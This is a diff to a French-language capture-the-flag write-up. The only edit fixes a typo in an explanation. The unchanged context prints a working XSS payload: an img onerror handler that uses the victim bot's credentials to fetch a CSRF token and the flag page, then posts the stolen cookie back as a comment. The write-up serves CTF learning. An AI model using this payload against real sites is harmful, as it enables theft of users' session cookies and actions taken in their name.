@@ -118,7 +118,7 @@ Le bon payload pour la solution finale est la suivante :
 "><img src=x onerror="fetch('/api/init_csrf',{credentials:'include'}).then(()=>fetch('/flag',{credentials:'include'})).then(()=>{var flag_cookie=document.cookie;fetch('/post_comment',{method:'POST',credentials:'include',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:'comment=FLAG='+encodeURIComponent(flag_cookie)})})"></img>
 ```
 
-Dans ce payload on crée une image qui n'as pas de source toujours pour faire en sorte que ça passe à l'execution du oneerror, lorsque cela est fait on récupère les informations du fichier /api/init_csrf donc le token CSRF du bot, on récupere c'est credentials quand cela est fait on récupere les information de la page /flag qui lui modifie le cookie du bot avec celui du flag
+Dans ce payload on crée une image qui n'as pas de source toujours pour faire en sorte que ça passe à l'execution du onerror, lorsque cela est fait on récupère les informations du fichier /api/init_csrf donc le token CSRF du bot, on récupere c'est credentials quand cela est fait on récupere les information de la page /flag qui lui modifie le cookie du bot avec celui du flag
 
 Mais qu'est-ce que les credentials ? c'est "une preuve d'identité par exemple un mot de passe, des données biométrique ou autre. vous pouvez retrouver.  
 
